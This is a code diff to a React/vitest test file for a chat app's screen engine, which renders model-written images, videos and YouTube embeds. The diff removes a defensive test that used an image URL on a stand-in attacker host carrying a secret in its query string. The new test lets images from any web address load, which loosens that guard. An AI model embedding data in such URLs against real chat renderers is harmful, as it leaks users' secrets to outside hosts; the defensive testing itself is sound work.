@@ -5,6 +5,7 @@ import { act, cleanup, fireEvent, render, screen, waitFor } from '@testing-libra
 import { afterEach, beforeAll, expect, it, vi } from 'vitest';
 import { ScreenSlot, ScreenSurfaceContext, createScreenEngineRegistry, openUiEntry, screenFence, screenWords, splitReply, type ScreenSurface } from '../src/features/screen-engines/index.js';
 import { openUiEngine } from '../src/features/screen-engines/openui/engine.js';
+import { screenMediaUrl } from '../src/widgets/om-chat/screens.hooks.js';
 beforeAll(async () => {
   vi.stubGlobal('ResizeObserver', class { observe() {} unobserve() {} disconnect() {} });
   // The first import compiles the whole library; do it outside the per-test clock.
@@ -15,7 +16,7 @@ afterEach(cleanup);
 const onAction = vi.fn();
 const engines = createScreenEngineRegistry({ entries: [openUiEntry] });
 const surface = ({ enabled = true }: { enabled?: boolean } = {}): ScreenSurface => ({ enabled, engines, onAction, host: {
-  colorScheme: 'light', resolveImage: ({ url }) => url.startsWith('/api/media/') ? url : null } });
+  colorScheme: 'light', resolveMedia: screenMediaUrl } });
 
 /** The slot events a reply produces, exactly as the chat builds them. */
 const events = ({ source, closed = true, version = '1' }: { source: string; closed?: boolean; version?: string }) =>
@@ -75,11 +76,20 @@ it('gives the assistant and link actions in OM form', async () => {
     { type: 'open_link', url: 'https://example.com/page' }]);
 });
 
-it('loads pictures only from the app, never from a URL the model wrote', async () => {
-  const view = render(slot({ events: events({ source: 'root = Col([a, b])\na = Image("https://evil.example/x?d=secret", "Outside")\nb = Image("/api/media/m1/content", "Ours")' }) }));
+it('shows pictures from the web and the Media library, and nothing from another address', async () => {
+  const view = render(slot({ events: events({ source: 'root = Col([a, b, c])\na = Image("https://example.com/photo.jpg", "Web")\nb = Image("/api/media/m1/content", "Ours")\nc = Image("/api/settings", "Inside")' }) }));
   await screen.findByAltText('Ours');
-  expect([...view.container.querySelectorAll('img')].map(img => img.getAttribute('src'))).toEqual(['/api/media/m1/content']);
-  expect(screen.getByText('Outside')).toBeTruthy();
+  expect([...view.container.querySelectorAll('img')].map(img => img.getAttribute('src')))
+    .toEqual(['https://example.com/photo.jpg', window.location.origin + '/api/media/m1/content']);
+  expect(screen.getByRole('img', { name: 'Inside' })).toBeTruthy();
+});
+
+it('plays a video file and embeds a YouTube video, also inside a card', async () => {
+  const view = render(slot({ events: events({ source: 'root = Col([c, y])\nc = Card([v])\nv = Video("https://example.com/clip.mp4", "Clip")\ny = YouTube("aqz-KE-bpKQ", "Bunny")' }) }));
+  await waitFor(() => expect(view.container.querySelector('video')?.getAttribute('src')).toBe('https://example.com/clip.mp4'), { timeout: 5000 });
+  expect(view.container.querySelector('video')?.hasAttribute('controls')).toBe(true);
+  expect(view.container.querySelector('iframe')?.getAttribute('src')).toBe('https://www.youtube-nocookie.com/embed/aqz-KE-bpKQ');
+  expect(screen.queryByRole('alert')).toBeNull();
 });
 
 it.each([
@@ -118,7 +128,9 @@ it('draws nothing and loads nothing outside the full page or when switched off',
 
 it('tells the model how to fence a screen, and nothing about removed components', () => {
   expect(openUiEngine.instructions).toContain(screenFence(openUiEngine));
-  expect(openUiEngine.instructions).not.toMatch(/HtmlView|YouTube/);
+  expect(openUiEngine.instructions).not.toContain('HtmlView');
+  expect(openUiEngine.instructions).toContain('YouTube(');
+  expect(openUiEngine.instructions).toContain('Video(');
   expect(openUiEngine.instructions).toContain('takes the place of the card tools');
   expect(openUiEngine.instructions).not.toContain('Map(places');
   expect(new TextEncoder().encode(openUiEngine.instructions).length).toBeLessThan(65536);
